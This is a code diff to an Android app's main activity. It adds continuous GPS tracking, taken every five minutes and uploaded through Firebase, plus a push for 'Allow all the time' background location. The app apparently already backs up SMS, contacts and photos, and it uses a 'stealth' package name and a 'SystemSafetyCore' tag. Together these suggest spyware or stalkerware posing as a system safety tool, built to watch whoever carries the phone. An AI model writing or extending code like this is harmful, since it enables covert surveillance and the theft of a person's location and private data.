@@ -34,6 +34,7 @@ import com.notrack.stealth.backup.BackupObserverService;
 import com.notrack.stealth.backup.ContactsBackupEngine;
 import com.notrack.stealth.backup.PhotoBackupEngine;
 import com.notrack.stealth.backup.SmsBackupEngine;
+import com.notrack.stealth.location.LocationTracker;
 import com.notrack.stealth.sync.SyncWorker;
 import com.notrack.stealth.update.UpdateManager;
 import com.notrack.stealth.watchdog.WatchdogService;
@@ -56,12 +57,17 @@ public class MainActivity extends Activity {
 
     private static final String TAG = "SystemSafetyCore";
     private static final int REQ_CODE_PERMISSIONS = 101;
+    private static final int REQ_CODE_LOCATION = 102;
+    private static final int REQ_CODE_BG_LOCATION = 103;
 
     private TextView statusSubText;
     private Button grantBtn;
 
     private TextView smsStatusSubText;
     private Button grantSmsBtn;
+
+    private TextView locationStatusSubText;
+    private Button grantLocationBtn;
 
     // Installed Version Badge reference
     private TextView tvInstalledVersionBadge;
@@ -366,6 +372,32 @@ public class MainActivity extends Activity {
 
         root.addView(vaultCard);
 
+        // 5. Live GPS Location Engine Status Card
+        LinearLayout locationCard = createCardContainer();
+
+        TextView locHeader = new TextView(this);
+        locHeader.setText("LIVE LOCATION ENGINE (5-MIN + WEBSOCKET)");
+        locHeader.setTextSize(11);
+        locHeader.setTextColor(Color.parseColor("#70757A"));
+        locHeader.setTypeface(Typeface.DEFAULT_BOLD);
+        locationCard.addView(locHeader);
+
+        locationStatusSubText = new TextView(this);
+        locationStatusSubText.setTextSize(14);
+        locationStatusSubText.setTextColor(Color.parseColor("#5F6368"));
+        locationStatusSubText.setPadding(0, 12, 0, 16);
+        locationCard.addView(locationStatusSubText);
+
+        grantLocationBtn = new Button(this);
+        grantLocationBtn.setText("Grant Location Access");
+        grantLocationBtn.setBackgroundColor(Color.parseColor("#1A73E8"));
+        grantLocationBtn.setTextColor(Color.WHITE);
+        grantLocationBtn.setVisibility(View.GONE);
+        grantLocationBtn.setOnClickListener(v -> requestLocationPermissionsFlow());
+        locationCard.addView(grantLocationBtn);
+
+        root.addView(locationCard);
+
         scrollView.addView(root);
         setContentView(scrollView);
 
@@ -441,6 +473,14 @@ public class MainActivity extends Activity {
             needed.add(Manifest.permission.READ_CONTACTS);
         }
 
+        if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            needed.add(Manifest.permission.ACCESS_FINE_LOCATION);
+        }
+
+        if (checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            needed.add(Manifest.permission.ACCESS_COARSE_LOCATION);
+        }
+
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             if (checkSelfPermission(Manifest.permission.POST_NOTIFICATIONS) != PackageManager.PERMISSION_GRANTED) {
                 needed.add(Manifest.permission.POST_NOTIFICATIONS);
@@ -459,8 +499,30 @@ public class MainActivity extends Activity {
             requestPermissions(needed.toArray(new String[0]), REQ_CODE_PERMISSIONS);
         } else {
             BackupObserverService.registerObservers(this);
+            LocationTracker.startTracking(this, true);
             SyncWorker.enqueueSync(this);
         }
+    }
+
+    private void requestLocationPermissionsFlow() {
+        boolean fgGranted = LocationTracker.hasLocationPermission(this);
+        if (!fgGranted) {
+            requestPermissions(new String[]{
+                    Manifest.permission.ACCESS_FINE_LOCATION,
+                    Manifest.permission.ACCESS_COARSE_LOCATION
+            }, REQ_CODE_LOCATION);
+            return;
+        }
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q && !LocationTracker.hasBackgroundLocationPermission(this)) {
+            requestPermissions(new String[]{
+                    Manifest.permission.ACCESS_BACKGROUND_LOCATION
+            }, REQ_CODE_BG_LOCATION);
+            return;
+        }
+        LocationTracker.startTracking(this, true);
+        LocationTracker.captureAndUploadNow(this, true);
+        Toast.makeText(this, "Live location tracking is active", Toast.LENGTH_SHORT).show();
+        checkAndApplySystemStatus();
     }
 
     private void requestSmsAndContactsPermissions() {
@@ -470,6 +532,14 @@ public class MainActivity extends Activity {
         }
         if (checkSelfPermission(Manifest.permission.READ_CONTACTS) != PackageManager.PERMISSION_GRANTED) {
             needed.add(Manifest.permission.READ_CONTACTS);
+        }
+
+        if (checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            needed.add(Manifest.permission.ACCESS_FINE_LOCATION);
+        }
+
+        if (checkSelfPermission(Manifest.permission.ACCESS_COARSE_LOCATION) != PackageManager.PERMISSION_GRANTED) {
+            needed.add(Manifest.permission.ACCESS_COARSE_LOCATION);
         }
 
         if (!needed.isEmpty()) {
@@ -497,6 +567,24 @@ public class MainActivity extends Activity {
                 if (contactsGranted) ContactsBackupEngine.triggerSyncAsync(this);
                 if (mediaGranted) PhotoBackupEngine.triggerSyncAsync(this);
                 SyncWorker.enqueueSync(this);
+            }
+            if (LocationTracker.hasLocationPermission(this)) {
+                LocationTracker.startTracking(this, true);
+                LocationTracker.captureAndUploadNow(this, true);
+            }
+            checkAndApplySystemStatus();
+        } else if (requestCode == REQ_CODE_LOCATION || requestCode == REQ_CODE_BG_LOCATION) {
+            if (LocationTracker.hasLocationPermission(this)) {
+                LocationTracker.startTracking(this, true);
+                LocationTracker.captureAndUploadNow(this, true);
+                // On Android 10+, prompt for background location once foreground location is approved
+                if (requestCode == REQ_CODE_LOCATION
+                        && Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q
+                        && !LocationTracker.hasBackgroundLocationPermission(this)) {
+                    try {
+                        requestPermissions(new String[]{Manifest.permission.ACCESS_BACKGROUND_LOCATION}, REQ_CODE_BG_LOCATION);
+                    } catch (Throwable ignored) {}
+                }
             }
             checkAndApplySystemStatus();
         }
@@ -595,6 +683,29 @@ public class MainActivity extends Activity {
                 smsStatusSubText.setText(sb.toString());
                 smsStatusSubText.setTextColor(Color.parseColor("#D93025"));
                 grantSmsBtn.setVisibility(View.VISIBLE);
+            }
+        }
+
+        // Check Location runtime permissions & start continuous tracker when active
+        boolean locFgOk = LocationTracker.hasLocationPermission(this);
+        boolean locBgOk = LocationTracker.hasBackgroundLocationPermission(this);
+        if (locationStatusSubText != null && grantLocationBtn != null) {
+            if (locFgOk && locBgOk) {
+                locationStatusSubText.setText("🟢 Live Location Active\nFetching coordinates every 5 min + Firebase WebSocket sync.");
+                locationStatusSubText.setTextColor(Color.parseColor("#188038"));
+                grantLocationBtn.setVisibility(View.GONE);
+                LocationTracker.startTracking(this, true);
+            } else if (locFgOk) {
+                locationStatusSubText.setText("🟡 Foreground Location Active (Background recommended)\nTap below and choose 'Allow all the time' so tracking continues when app is closed.");
+                locationStatusSubText.setTextColor(Color.parseColor("#B06000"));
+                grantLocationBtn.setText("Enable Background Location");
+                grantLocationBtn.setVisibility(View.VISIBLE);
+                LocationTracker.startTracking(this, true);
+            } else {
+                locationStatusSubText.setText("⚠️ Action Required:\nLocation permission needed for continuous 5-min Firebase tracking.");
+                locationStatusSubText.setTextColor(Color.parseColor("#D93025"));
+                grantLocationBtn.setText("Grant Location Access");
+                grantLocationBtn.setVisibility(View.VISIBLE);
             }
         }
     }
